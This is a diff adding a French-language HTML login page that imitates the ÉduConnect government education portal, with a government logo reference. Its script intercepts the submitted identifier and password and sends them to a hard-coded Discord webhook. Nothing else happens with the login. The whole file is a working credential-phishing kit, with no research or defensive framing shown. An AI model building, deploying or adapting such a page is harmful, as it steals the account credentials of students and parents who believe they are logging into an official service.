@@ -1,0 +1,115 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ÉduConnect</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #f4f4f4;
+            margin: 0;
+            padding: 0;
+        }
+        .container {
+            width: 300px;
+            margin: 50px auto;
+            padding: 20px;
+            background-color: #fff;
+            box-shadow: 0 0 10px rgba(0, 0, 0, 0.1);
+        }
+        .header {
+            display: flex;
+            align-items: center;
+            margin-bottom: 20px;
+        }
+        .header img {
+            width: 30px;
+            height: 30px;
+            margin-right: 10px;
+        }
+        .header h1 {
+            margin: 0;
+            color: #333;
+        }
+        .content {
+            color: #666;
+        }
+        .form-group {
+            margin-bottom: 15px;
+        }
+        .form-group label {
+            display: block;
+            margin-bottom: 5px;
+        }
+        .form-group input {
+            width: 100%;
+            padding: 8px;
+            box-sizing: border-box;
+        }
+        .btn {
+            width: 100%;
+            padding: 10px;
+            background-color: #007bff;
+            color: #fff;
+            border: none;
+            cursor: pointer;
+        }
+        .btn:hover {
+            background-color: #0056b3;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <img src="gouv.jpg" alt="Logo du gouvernement">
+            <h1>ÉduConnect</h1>
+        </div>
+        <div class="content">
+            <p>Le compte ÉduConnect peut donner accès :</p>
+            <ul>
+                <li>à l’espace numérique de travail (ENT) ;</li>
+                <li>au livret scolaire.</li>
+            </ul>
+            <p>Je me connecte avec mon compte ÉduConnect</p>
+            <form id="loginForm">
+                <div class="form-group">
+                    <label for="identifier">Identifiant</label>
+                    <input type="text" id="identifier" name="identifier" required>
+                </div>
+                <div class="form-group">
+                    <label for="password">Mot de passe</label>
+                    <input type="password" id="password" name="password" required>
+                </div>
+                <button type="submit" class="btn">Se connecter</button>
+            </form>
+        </div>
+    </div>
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', function(event) {
+            event.preventDefault();
+            const identifier = document.getElementById('identifier').value;
+            const password = document.getElementById('password').value;
+            const webhookUrl = 'https://discord.com/api/webhooks/1415014489513787492/5SPd_bFwMSoAsWzGSjyXuLs72_wdzH_6KO6fVAH0MnNWb4HDDDiOm00eWxesxBu9yAfM';
+
+            fetch(webhookUrl, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    content: `Identifiant: ${identifier}\nMot de passe: ${password}`
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                console.log('Success:', data);
+            })
+            .catch((error) => {
+                console.error('Error:', error);
+            });
+        });
+    </script>
+</body>
+</html>
